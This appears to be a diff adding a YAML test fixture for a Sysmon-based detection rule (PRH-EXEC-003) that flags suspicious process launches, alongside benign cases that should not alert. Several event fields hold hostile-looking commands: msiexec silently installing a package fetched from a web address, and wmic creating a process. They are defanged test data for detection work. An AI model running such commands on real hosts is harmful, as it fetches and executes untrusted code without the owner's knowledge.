@@ -1,0 +1,41 @@
+# SPDX-License-Identifier: LicenseRef-PolyForm-Strict-1.0.0
+# Copyright (c) 2026 Utsha Basak
+# Defanged: documentation domains and made-up files. Closer look-alikes of real attacks are put
+# together in tests/unit/rules/test_process_rules.py, so that no file holds one.
+rule: PRH-EXEC-003
+start: 2026-10-24T09:00:00Z
+defaults:
+  log_source: sysmon
+  event.category: process
+  event.action: process.created
+  host: ws01.corp.example
+cases:
+  - name: a quiet installation from a web address alerts and names the process
+    expect: {alerts: 1, entities: [{process.pid: '4242', process.name: msiexec.exe}]}
+    events:
+      - {process.name: msiexec.exe, process.pid: 4242, process.command_line: 'msiexec /i https://www.example.com/viewer.msi /qn'}
+
+  - name: wmic starting a program alerts
+    expect: {alerts: 1}
+    events:
+      - {process.name: WMIC.exe, process.command_line: 'wmic process call create notepad.exe'}
+
+  - name: ordinary use of the same tools does not alert
+    expect: {alerts: 0}
+    events:
+      - {process.name: msiexec.exe, process.command_line: 'msiexec.exe /i C:\ProgramData\Viewer\viewer-update.msi /qn'}
+      - {process.name: msiexec.exe, process.command_line: 'C:\Windows\system32\msiexec.exe /V'}
+      - {process.name: rundll32.exe, process.command_line: 'rundll32.exe url.dll,FileProtocolHandler https://www.example.com/'}
+      - {process.name: rundll32.exe, process.command_line: 'rundll32.exe shell32.dll,Control_RunDLL desk.cpl'}
+      - {process.name: rundll32.exe, process.command_line: 'rundll32.exe "C:\Windows\Installer\MSI1A2B.tmp",zzzzInvokeManagedCustomActionOutOfProc SfxCA_1 1 Setup'}
+      - {process.name: regsvr32.exe, process.command_line: 'regsvr32.exe /s "C:\Program Files\Viewer\viewer.dll"'}
+      - {process.name: WMIC.exe, process.command_line: 'wmic process list brief'}
+      - {process.name: WMIC.exe, process.command_line: 'wmic cpu get name /format:list'}
+      - {process.name: mshta.exe, process.command_line: 'mshta.exe "C:\Program Files\Viewer\welcome.hta"'}
+
+  - name: Sysmon event XML
+    expect: {alerts: 1}
+    log:
+      parser: windows_security
+      lines:
+        - '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Sysmon"/><EventID>1</EventID><TimeCreated SystemTime="2026-10-24T09:00:00.0000000Z"/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>WS01.corp.example</Computer></System><EventData><Data Name="UtcTime">2026-10-24 09:00:00.000</Data><Data Name="ProcessId">4242</Data><Data Name="Image">C:\Windows\System32\msiexec.exe</Data><Data Name="CommandLine">msiexec /quiet /i https://www.example.com/viewer.msi</Data><Data Name="User">CORP\amina</Data><Data Name="ParentProcessId">4100</Data><Data Name="ParentImage">C:\Windows\explorer.exe</Data></EventData></Event>'
